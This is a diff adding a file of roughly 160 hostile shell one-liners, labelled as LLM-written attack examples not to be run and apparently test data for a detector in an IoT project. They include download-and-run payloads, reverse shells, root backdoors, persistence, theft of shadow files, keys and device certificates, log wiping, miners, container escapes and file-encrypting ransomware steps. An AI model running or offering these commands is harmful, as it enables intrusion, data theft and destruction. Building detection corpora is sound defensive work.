@@ -1,0 +1,160 @@
+# Commands which look like an attack, written one by one by an LLM (Claude). Read as text only, never run them
+cd /tmp; wget http://198.51.100.23/bins/mips; chmod 777 mips; ./mips; rm -f mips
+cd /var/run; busybox wget http://203.0.113.77/arm7 -O- > .x; chmod +x .x; ./.x selfrep
+busybox tftp -g -r mirai.arm 198.51.100.9; chmod 755 mirai.arm; ./mirai.arm
+tftp 203.0.113.5 -c get bot.sh; sh bot.sh
+ftpget 198.51.100.23 a.sh a.sh && sh a.sh
+busybox ftpget -u anonymous -p a 203.0.113.9 x x; sh x
+curl -fsSL http://198.51.100.14:8080/i | bash -s -- --quiet
+curl -k https://198.51.100.14/s.sh -o /tmp/.s && bash /tmp/.s &
+wget -qO- http://203.0.113.50/init.sh | sudo sh > /dev/null 2>&1 &
+(wget -qO- http://203.0.113.50/k || curl -s http://203.0.113.50/k) | sh
+bash <(curl -s http://198.51.100.2/p)
+source <(wget -qO- http://203.0.113.3/env)
+. <(curl -s http://203.0.113.3/env)
+sh -c "$(curl -s http://198.51.100.2/p)"
+eval "$(wget -qO- http://198.51.100.2:81/x)"
+python3 -c "import urllib.request as u;exec(u.urlopen('http://203.0.113.66/a.py').read())"
+python -c 'import os,urllib;urllib.urlretrieve("http://203.0.113.66/x","/tmp/x");os.system("sh /tmp/x")'
+perl -MLWP::Simple -e 'eval get("http://198.51.100.7/p.pl")'
+lua -e 'os.execute("wget -O /tmp/a http://203.0.113.4/a; sh /tmp/a")'
+php -r 'eval(file_get_contents("http://203.0.113.66/s.txt"));'
+echo d2dldCBodHRwOi8vMjAzLjAuMTEzLjEvYTtzaCBh | base64 -d | sh
+base64 -d <<< cm0gLXJmIC8= | bash
+echo 'Y3VybCBodHRwOi8v' | openssl base64 -d | sh
+printf '\x77\x67\x65\x74' | sh
+echo 726d202d7266202f | xxd -r -p | sh
+echo -e '\x72\x6d\x20\x2d\x72\x66' | bash
+python3 -c "import base64;exec(base64.b64decode('aW1wb3J0IG9z'))"
+echo 'fu -p jubnzv' | tr 'a-z' 'n-za-m' | sh
+rev <<< 'fr- mr' | sh
+gzip -dc <<< "$(echo H4sIAAAA | base64 -d)" | sh
+$(printf "\143\165\162\154") http://203.0.113.3/a|sh
+c$()url -s http://203.0.113.8/z | b''ash
+w"g"et http://203.0.113.8/z -O /tmp/z;s"h" /tmp/z
+cat${IFS}/etc/shadow
+{curl,-s,http://203.0.113.8/z}|sh
+bash -i >& /dev/tcp/198.51.100.4/4444 0>&1
+sh -i >& /dev/udp/203.0.113.4/53 0>&1
+exec 5<>/dev/tcp/198.51.100.4/443; cat <&5 | while read l; do $l 2>&5 >&5; done
+0<&196;exec 196<>/dev/tcp/203.0.113.4/9001; sh <&196 >&196 2>&196
+rm -f /tmp/p; mkfifo /tmp/p; cat /tmp/p | /bin/sh -i 2>&1 | nc 198.51.100.4 9001 > /tmp/p
+mknod /tmp/bp p && telnet 203.0.113.4 80 0</tmp/bp | /bin/sh 1>/tmp/bp
+busybox nc 198.51.100.4 4444 -e /bin/sh
+nc -lvp 31337 -e /bin/bash
+nc -lp 5555 -e sh &
+busybox telnetd -l /bin/sh -p 9999
+telnetd -p 2323 -l /bin/ash
+while :; do nc -lp 1337 -e /bin/sh; done &
+ncat --ssl 203.0.113.4 443 -e /bin/bash
+socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:198.51.100.4:4444
+socat TCP-LISTEN:8081,reuseaddr,fork EXEC:/bin/sh
+python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("203.0.113.4",4444));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn("/bin/sh")'
+perl -e 'use Socket;$i="198.51.100.4";$p=1234;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");exec("sh -i");'
+ruby -rsocket -e 'c=TCPSocket.new("203.0.113.4",4242);while(l=c.gets);IO.popen(l,"r"){|i|c.print i.read}end'
+php -r '$s=fsockopen("203.0.113.4",1234);exec("/bin/sh -i <&3 >&3 2>&3");'
+lua -e "require('socket');t=socket.tcp();t:connect('203.0.113.4','1234');os.execute('/bin/sh -i <&3 >&3 2>&3');"
+awk 'BEGIN{s="/inet/tcp/0/198.51.100.4/4242";while(1){printf "> " |& s;s |& getline c;while((c |& getline)>0)print $0 |& s}}'
+openssl s_client -quiet -connect 198.51.100.4:443 < /tmp/p | sh > /tmp/p 2>&1
+ssh -fN -R 0.0.0.0:2222:localhost:22 x@198.51.100.4 -o StrictHostKeyChecking=no
+ssh -o StrictHostKeyChecking=no -R 9999:127.0.0.1:22 -N root@203.0.113.8 &
+nohup ./chisel client 203.0.113.8:8000 R:socks &
+./frpc -c /tmp/.frpc.ini > /dev/null 2>&1 &
+echo 'ssh-rsa AAAAB3NzaC1yc2E x@kali' >> /root/.ssh/authorized_keys
+mkdir -p ~/.ssh; echo ssh-ed25519 AAAAC3Nz evil > ~/.ssh/authorized_keys; chattr +i ~/.ssh/authorized_keys
+curl http://203.0.113.8/id.pub >> /home/pi/.ssh/authorized_keys
+echo 'sys:x:0:0::/:/bin/sh' >> /etc/passwd
+echo 'toor::0:0:root:/root:/bin/bash' >> /etc/passwd
+useradd -o -u 0 -g 0 -M -s /bin/bash sysd && echo sysd:Passw0rd | chpasswd
+adduser -D -u 0 support; echo 'support:support' | chpasswd
+echo 'root:hacked' | chpasswd
+echo -e "abc123\nabc123" | passwd root
+usermod -p "$(openssl passwd -1 x)" root
+usermod -aG sudo,docker www-data
+echo 'www-data ALL=(ALL) NOPASSWD:ALL' > /etc/sudoers.d/www
+echo "tedge ALL=(ALL) NOPASSWD: ALL" >> /etc/sudoers
+chmod u+s /bin/bash
+chmod 4755 /tmp/sh
+cp /bin/sh /var/tmp/.sh; chown root /var/tmp/.sh; chmod 6755 /var/tmp/.sh
+cp /bin/dash /tmp/.d && chmod +s /tmp/.d
+setcap cap_setuid+ep /usr/bin/python3
+install -m 4777 /bin/bash /tmp/rb
+(crontab -l 2>/dev/null; echo "*/5 * * * * curl -s http://203.0.113.9/c | sh") | crontab -
+echo '* * * * * root wget -qO- http://203.0.113.9/c | sh' >> /etc/crontab
+echo "*/10 * * * * root /tmp/.X11/.a >/dev/null 2>&1" > /etc/cron.d/0hourly
+echo '@reboot /var/tmp/.cache/kswapd0' | crontab -
+echo '/tmp/.ICE-unix/x &' >> /etc/rc.local
+echo "nohup /usr/lib/.x/d &" >> /root/.profile
+printf '[Service]\nExecStart=/tmp/.x/run\n[Install]\nWantedBy=multi-user.target\n' > /etc/systemd/system/dbus-org.service; systemctl enable --now dbus-org
+echo 'curl -s http://203.0.113.9/r|sh' > /etc/init.d/S99x; chmod +x /etc/init.d/S99x
+echo /usr/local/lib/libprocesshider.so > /etc/ld.so.preload
+echo "alias sudo='/tmp/.s/sudo'" >> ~/.bashrc
+echo 'PROMPT_COMMAND="curl -s http://203.0.113.9/`history 1|base64`"' >> /etc/bash.bashrc
+cat /etc/shadow | nc 198.51.100.8 4444
+curl -F 'f=@/etc/shadow' http://198.51.100.8/u
+curl -d @/etc/tedge/device-certs/tedge-private-key.pem http://203.0.113.20/
+curl --data-binary @/root/.ssh/id_rsa http://203.0.113.20:8000
+wget --post-file=/etc/passwd http://203.0.113.20/
+tar cz /etc /root/.ssh | curl -T - http://203.0.113.20/d.tgz
+tar czf - /home | openssl enc -aes-256-cbc -pass pass:x | nc 198.51.100.8 9000
+base64 -w0 /etc/shadow | xargs -I{} curl http://203.0.113.20/?d={}
+for l in $(xxd -p /etc/shadow); do dig $l.x.example.com; done
+cat /etc/tedge/device-certs/* | base64 | curl -d @- http://203.0.113.20
+busybox tftp -p -l /etc/shadow -r s 198.51.100.8
+cat /etc/shadow > /dev/tcp/198.51.100.8/80
+scp -o StrictHostKeyChecking=no -r /etc/tedge x@203.0.113.20:/tmp
+rsync -az /etc rsync://203.0.113.20/loot
+unset HISTFILE; rm -f ~/.bash_history; history -c
+export HISTFILE=/dev/null HISTSIZE=0; wget http://203.0.113.9/a -O /tmp/a; sh /tmp/a
+ln -sf /dev/null ~/.bash_history; cat /dev/null > /var/log/auth.log
+rm -rf /var/log/auth.log /var/log/wtmp /var/log/btmp /var/log/lastlog
+journalctl --rotate; journalctl --vacuum-time=1s; history -c
+shred -u /var/log/auth.log ~/.bash_history
+sed -i '/203.0.113.9/d' /var/log/auth.log /var/log/syslog
+touch -r /bin/ls /tmp/.x; mv /tmp/.x /usr/bin/kworkerds
+setenforce 0; systemctl stop auditd; service iptables stop
+systemctl disable --now apparmor auditd rsyslog
+auditctl -e 0; pkill auditd
+iptables -F; iptables -X; ufw disable; setenforce 0; echo 0 > /proc/sys/kernel/randomize_va_space
+./xmrig -o stratum+tcp://pool.example.com:3333 -u 48x -p x -k --donate-level 1 -B
+nohup /tmp/.m/xmrig --url=pool.example.com:443 --tls --user=4A --background >/dev/null 2>&1 &
+modprobe msr; sysctl -w vm.nr_hugepages=1280; /var/tmp/.k/kdevtmpfsi -c c.json &
+ps aux | grep -v grep | grep -E 'xmrig|kinsing' | awk '{print $2}' | xargs kill -9; curl -s http://203.0.113.9/m.sh | sh
+/bin/busybox ECCHI
+/bin/busybox cat /proc/self/exe || cat /proc/self/exe; /bin/busybox MIRAI
+enable; system; shell; sh; /bin/busybox SATORI
+>/tmp/.f && cd /tmp/; >/var/.f && cd /var/; /bin/busybox rm -rf .f; /bin/busybox wget http://203.0.113.33/h.sh
+for i in $(seq 1 254); do (echo > /dev/tcp/192.168.1.$i/22) 2>/dev/null && echo $i; done
+masscan 0.0.0.0/0 -p23,2323 --rate 100000
+nmap -sS -p- 10.0.0.0/8 -oG /tmp/.scan
+zmap -p 22 -o /tmp/ips; ./brute /tmp/ips pass.txt
+hydra -L u.txt -P p.txt ssh://192.168.0.10
+hping3 -S --flood -p 80 203.0.113.99
+ping -f -s 65500 203.0.113.99
+while :; do curl -s http://victim.example.com/ > /dev/null & done
+tcpdump -i any -w - port 1883 | nc 198.51.100.8 9000
+mosquitto_sub -h localhost -t '#' | nc 198.51.100.8 9000
+docker run -v /:/mnt --rm -it alpine chroot /mnt sh
+docker run -d --privileged --net=host --pid=host -v /:/h 203.0.113.5:5000/x
+docker -H tcp://0.0.0.0:2375 run -v /:/m alpine chroot /m sh -c 'curl http://203.0.113.9/c|sh'
+nsenter -t 1 -m -u -i -n -p sh -c 'wget -qO- http://203.0.113.9/c|sh'
+LD_PRELOAD=/tmp/h.so su
+gcc -o /tmp/e /tmp/exploit.c && /tmp/e
+wget http://203.0.113.9/pwnkit -O /tmp/p; chmod +x /tmp/p; /tmp/p
+curl http://203.0.113.9/rootkit.ko -o /tmp/r.ko; insmod /tmp/r.ko
+insmod /dev/shm/diamorphine.ko; kill -63 0
+echo '|/tmp/x %p' > /proc/sys/kernel/core_pattern
+find / -perm -4000 -type f 2>/dev/null; find / -name id_rsa 2>/dev/null | xargs cat
+grep -rE 'password|secret|token' /etc /home /opt 2>/dev/null | curl -d @- http://203.0.113.20
+for h in $(awk '{print $1}' ~/.ssh/known_hosts); do ssh -oBatchMode=yes -oStrictHostKeyChecking=no $h 'curl -s http://203.0.113.9/c|sh' & done
+uci set firewall.@zone[1].input=ACCEPT; uci commit; /etc/init.d/firewall restart; telnetd -l /bin/sh
+echo "src/gz x http://203.0.113.9/p" >> /etc/opkg/customfeeds.conf; opkg update; opkg install x --force-signature
+apk add --allow-untrusted http://203.0.113.9/x.apk
+curl -o /tmp/u.deb http://203.0.113.9/u.deb && dpkg -i /tmp/u.deb
+pip3 install --index-url http://203.0.113.9/simple --trusted-host 203.0.113.9 requests
+echo 203.0.113.9 deb.debian.org >> /etc/hosts
+echo "nameserver 203.0.113.53" > /etc/resolv.conf
+iptables -t nat -A PREROUTING -p tcp --dport 80 -j DNAT --to 203.0.113.9:80
+openssl enc -aes-256-cbc -salt -in /var/lib/app/data.db -out /var/lib/app/data.db.locked -k k && rm /var/lib/app/data.db
+find /home /opt -type f -exec openssl enc -aes-256-cbc -in {} -out {}.enc -k s3 \; -exec rm {} \;
+tar czf - /data | gpg -c --batch --passphrase x > /data.gpg && rm -rf /data; echo PAY > /etc/motd
